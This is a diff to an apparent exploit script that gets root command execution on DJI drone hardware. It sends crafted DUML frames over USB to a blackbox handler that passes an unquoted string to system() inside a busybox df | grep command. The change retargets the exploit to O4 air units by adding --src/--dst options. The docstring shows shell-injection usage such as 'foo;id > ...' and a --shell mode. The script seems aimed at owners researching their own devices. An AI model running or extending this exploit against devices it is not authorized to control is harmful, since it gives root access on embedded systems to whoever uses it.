@@ -9,6 +9,12 @@ the handler still exists).
 
 Vector: DUML frame sender 0x0A -> 0x5D (dji_blackbox), cmd_set 0x19,
 cmd_id 0x31, type 0x40, payload  01 02 00 <len> <client string> 00.
+
+Air units speak the same handler on a different address: on the O4 series
+the blackbox service answers dst 0x1D (reported for the O4 Lite `za530`,
+fw 01.00.0100..0400). Use --src/--dst to retarget instead of editing the
+constants; the payload, reply codes and USB pipe (2ca3:0020, MI4, 0x04/0x85)
+are unchanged.
 The handler copies the string into  "busybox df | grep <string>"  and
 runs it with system() as uid 0 in u:r:dji_services:s0. Unquoted ⇒ shell
 metacharacters work.
@@ -39,6 +45,7 @@ Usage:
   exp_blackbox_rce.py --marker --send --yes
   exp_blackbox_rce.py --cmd "foo;id > /blackbox/system/odji_id.txt" --send --yes
   exp_blackbox_rce.py --shell --send --yes
+  exp_blackbox_rce.py --dst 0x1D --probe --send --yes   # O4 air unit
 """
 import argparse
 import json
@@ -51,8 +58,8 @@ sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 from duml.client import DumlClient          # noqa: E402
 from duml.transport import UsbTransport     # noqa: E402
 
-SRC = 0x0A          # blackbox service only answers sender 0x0a
-DST = 0x5D          # dji_blackbox
+SRC_DEFAULT = 0x0A  # blackbox service only answers sender 0x0a
+DST_DEFAULT = 0x5D  # dji_blackbox on N3; O4 air units answer 0x1D (--dst 0x1D)
 CS, CID = 0x19, 0x31
 
 LOG_DIR = os.environ.get("OPENDJI_LOG_DIR", "")
@@ -90,6 +97,11 @@ def main():
                          "string filter; still <255 B, logged, --send --yes)")
     ap.add_argument("--send", action="store_true", help="actually transmit")
     ap.add_argument("--yes", action="store_true", help="owner confirmation")
+    ap.add_argument("--src", type=lambda s: int(s, 0), default=SRC_DEFAULT,
+                    help=f"DUML sender id (default {SRC_DEFAULT:#04x})")
+    ap.add_argument("--dst", type=lambda s: int(s, 0), default=DST_DEFAULT,
+                    help=f"DUML destination id (default {DST_DEFAULT:#04x}; "
+                         "O4 air units use 0x1D)")
     ap.add_argument("--wait", type=float, default=0.6)
     ap.add_argument("--log-dir", default=LOG_DIR,
                     help="optional directory for blackbox-rce.{txt,jsonl}")
@@ -121,8 +133,10 @@ def main():
         jlog = os.devnull
 
     if not device_alive():
-        print("no N3 on USB bus (2ca3:0020)", file=sys.stderr)
+        print("no DJI DUML device on USB bus (2ca3:0020)", file=sys.stderr)
         return 1
+
+    src, dst = args.src, args.dst
 
     def ctrl_payload(byte0: int) -> bytes:
         return bytes([byte0, 0x02, 0x00, 0x03]) + b"foo" + b"\x00"
@@ -157,17 +171,18 @@ def main():
     with open(logpath, "a", buffering=1) as log, \
             open(jlog, "a", buffering=1) as jl, \
             UsbTransport.find() as t:
-        client = DumlClient(t, source=SRC, seq=0xE000)
+        client = DumlClient(t, source=src, seq=0xE000)
         log.write(f"# {time.strftime('%H:%M:%S')} blackbox-rce run: "
                   f"{[(f'{c:#04x}/{i:#04x}', n) for c, i, _, n in cmds]}\n")
 
         def ex(cs, cid, payload, label):
             if not args.send:
-                print(f"DRY  0a->5d {cs:02x}/{cid:02x} payload={payload.hex()}  [{label}]")
+                print(f"DRY  {src:02x}->{dst:02x} {cs:02x}/{cid:02x} "
+                      f"payload={payload.hex()}  [{label}]")
                 return None
-            req = client.send(DST, cs, cid, payload, cmd_type=0x40)
-            log.write(f"TX 0a->5d seq={req.seq:#06x} {cs:02x}/{cid:02x} "
-                      f"[{len(payload)}B] {payload.hex()}\n")
+            req = client.send(dst, cs, cid, payload, cmd_type=0x40)
+            log.write(f"TX {src:02x}->{dst:02x} seq={req.seq:#06x} "
+                      f"{cs:02x}/{cid:02x} [{len(payload)}B] {payload.hex()}\n")
             frames = []
             end = time.monotonic() + args.wait
             while time.monotonic() < end:
